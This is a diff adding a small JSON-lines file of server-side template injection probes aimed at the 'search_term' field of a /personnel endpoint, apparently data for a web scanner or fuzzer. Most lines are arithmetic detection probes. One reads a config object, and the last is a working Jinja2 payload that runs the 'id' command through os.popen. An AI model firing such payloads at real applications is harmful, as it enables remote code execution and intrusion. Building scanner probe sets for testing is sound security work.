@@ -1,0 +1,5 @@
+{"path": "/personnel", "method": "POST", "location": "body-form", "param": "search_term", "raw": "{{137*139}} gt_{nonce}", "decoded": "{{137*139}} gt_{nonce}", "family": "arithmetic"}
+{"path": "/personnel", "method": "POST", "location": "body-form", "param": "search_term", "raw": "{{111*113}} gt_{nonce}", "decoded": "{{111*113}} gt_{nonce}", "family": "arithmetic"}
+{"path": "/personnel", "method": "POST", "location": "body-form", "param": "search_term", "raw": "{{211+229}} gt_{nonce}", "decoded": "{{211+229}} gt_{nonce}", "family": "arithmetic"}
+{"path": "/personnel", "method": "POST", "location": "body-form", "param": "search_term", "raw": "{{137*139}} gt_{nonce} {{config.__class__}}", "decoded": "{{137*139}} gt_{nonce} {{config.__class__}}", "family": "file_read"}
+{"path": "/personnel", "method": "POST", "location": "body-form", "param": "search_term", "raw": "{{137*139}} gt_{nonce} {{ cycler.__init__.__globals__.os.popen('id').read() }}", "decoded": "{{137*139}} gt_{nonce} {{ cycler.__init__.__globals__.os.popen('id').read() }}", "family": "command"}
